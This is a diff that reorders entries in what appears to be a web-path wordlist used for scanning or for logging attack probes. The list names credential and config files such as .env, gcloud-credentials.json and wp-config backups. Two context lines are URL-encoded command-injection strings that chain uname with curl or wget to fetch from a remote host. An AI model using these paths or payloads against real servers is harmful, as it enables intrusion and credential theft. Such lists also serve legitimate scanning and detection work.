@@ -200,9 +200,9 @@ v3
 bak
 developer
 developmentserver
+metadatauploader
 ec2-user
 erp
-metadatauploader
 mysql.sql
 server.js
 base
@@ -281,9 +281,9 @@ aab8
 configs
 dana-na
 .env:80
-update
 Bin
 ScreenConnect.ClientSetup.msi
+update
 +CSCOE+
 logon.html
 examples
@@ -695,6 +695,7 @@ wp-2019
 .env_prod
 .hg
 .yarnrc.yml
+Auth
 _static
 autodiscover.xml
 db.sqlite
@@ -719,7 +720,6 @@ withMySQL
 withRedis
 wp-config.php.swp
 .cache
-Auth
 acme-challenge
 adminer
 application_default_credentials.json
@@ -962,6 +962,7 @@ Login.xhtml
 OA_HTML
 Orion
 RASHTML5Gateway
+Web
 _debugbar
 admin.php
 admin_login.html
@@ -1054,7 +1055,6 @@ ztp_gate.php
 Json
 META-INF
 Panels.txt
-Web
 _ignition
 amplify.yaml
 amplify.yml
@@ -1375,6 +1375,7 @@ widgets
 workplace
 www.baidu.com:443
 x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9600.16384_none_1265bfaabed56d74
+zabbix
 zxtm
 .anthropic
 .bzr
@@ -1437,6 +1438,7 @@ error_log
 eventmanager
 extensions
 fav.png
+favicon-32x32.png
 fly.toml
 gcloud-credentials.json
 gcp
@@ -1503,7 +1505,6 @@ webpack.config.js
 wp-config.php-backup
 www.google.com:443
 wwwroot
-zabbix
 $%28uname$%7BIFS%7D-n%29%7C%7Ccurl$%7BIFS%7D-fsSL$%7BIFS%7D-m$%7BIFS%7D4$%7BIFS%7Dhttp:
 $%28uname$%7BIFS%7D-n%29%7C%7Cwget$%7BIFS%7D-qO-$%7BIFS%7D-T$%7BIFS%7D4$%7BIFS%7Dhttp:
 %00s3
@@ -1719,7 +1720,6 @@ express
 extlib
 faspex
 fastcgi.conf
-favicon-32x32.png
 fileserver
 films
 firebase.json
